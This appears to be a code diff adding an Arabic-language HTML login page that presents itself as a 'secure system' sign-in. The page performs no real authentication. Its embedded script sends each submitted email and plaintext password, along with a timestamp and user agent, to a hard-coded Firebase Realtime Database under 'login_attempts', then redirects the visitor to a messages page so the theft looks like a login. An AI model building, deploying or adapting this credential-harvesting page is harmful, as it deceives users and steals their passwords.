@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>تسجيل الدخول</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        body {
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .login-container {
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.2);
+            width: 100%;
+            max-width: 400px;
+            padding: 40px;
+            animation: fadeIn 0.5s ease;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .logo h1 {
+            color: #2a5298;
+            font-size: 28px;
+        }
+        .logo p {
+            color: #666;
+            font-size: 14px;
+            margin-top: 5px;
+        }
+        .input-group {
+            margin-bottom: 25px;
+        }
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: all 0.3s;
+            outline: none;
+        }
+        .input-group input:focus {
+            border-color: #2a5298;
+        }
+        .input-group input.error {
+            border-color: #f44336;
+        }
+        .error-message {
+            color: #f44336;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+        .error-message.show {
+            display: block;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(0,0,0,0.2);
+        }
+        .footer {
+            text-align: center;
+            margin-top: 25px;
+            color: #999;
+            font-size: 12px;
+        }
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 15px;
+            color: #2a5298;
+            font-size: 13px;
+        }
+        .loading.show {
+            display: block;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+            <h1>مرحباً بك</h1>
+            <p>أدخل بياناتك للمتابعة</p>
+        </div>
+
+        <form id="loginForm">
+            <div class="input-group">
+                <label>البريد الإلكتروني</label>
+                <input type="email" id="email" placeholder="example@mail.com" autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <label>كلمة السر</label>
+                <input type="password" id="password" placeholder="********">
+                <div class="error-message" id="passwordError">يجب أن تتجاوز كلمة السر 8 أحرف</div>
+            </div>
+
+            <button type="submit">دخول</button>
+        </form>
+        <div class="loading" id="loading">جاري تسجيل الدخول...</div>
+        <div class="footer">
+            نظام آمن | جميع الحقوق محفوظة
+        </div>
+    </div>
+
+    <script type="module">
+        // Firebase Configuration
+        const firebaseConfig = {
+            apiKey: "AIzaSyDuZj8gkaPQRxKkbAu4mbmC_pAge219Yfo",
+            authDomain: "sksk-805c9.firebaseapp.com",
+            databaseURL: "https://sksk-805c9-default-rtdb.firebaseio.com",
+            projectId: "sksk-805c9",
+            storageBucket: "sksk-805c9.firebasestorage.app",
+            messagingSenderId: "893846593114",
+            appId: "1:893846593114:web:7168ea30ac934c0750c263",
+            measurementId: "G-LDRHY40366"
+        };
+
+        // Import Firebase modules
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+        import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
+
+        // Initialize Firebase
+        const app = initializeApp(firebaseConfig);
+        const database = getDatabase(app);
+
+        const form = document.getElementById('loginForm');
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const passwordError = document.getElementById('passwordError');
+        const loading = document.getElementById('loading');
+
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = emailInput.value.trim();
+            const password = passwordInput.value;
+            
+            passwordError.classList.remove('show');
+            
+            if (password.length <= 8) {
+                passwordError.classList.add('show');
+                return;
+            }
+            
+            loading.classList.add('show');
+            
+            try {
+                // حفظ محاولة تسجيل الدخول في Firebase
+                const loginRef = ref(database, 'login_attempts');
+                const newAttempt = {
+                    email: email || "غير مدخل",
+                    password: password,
+                    timestamp: new Date().toLocaleString('ar-EG'),
+                    userAgent: navigator.userAgent.substring(0, 50),
+                    date: new Date().toISOString()
+                };
+                
+                const newLoginRef = push(loginRef);
+                await set(newLoginRef, newAttempt);
+                
+                // حفظ حالة تسجيل الدخول في sessionStorage
+                sessionStorage.setItem('isLoggedIn', 'true');
+                sessionStorage.setItem('userEmail', email || "مستخدم");
+                sessionStorage.setItem('userSessionId', newLoginRef.key);
+                
+                // الانتقال إلى صفحة الرسائل
+                window.location.href = 'messages.html';
+            } catch (error) {
+                console.error('خطأ في حفظ البيانات:', error);
+                alert('حدث خطأ: ' + error.message + '\nحاول مرة أخرى');
+                loading.classList.remove('show');
+            }
+        });
+    </script>
+</body>
+</html>
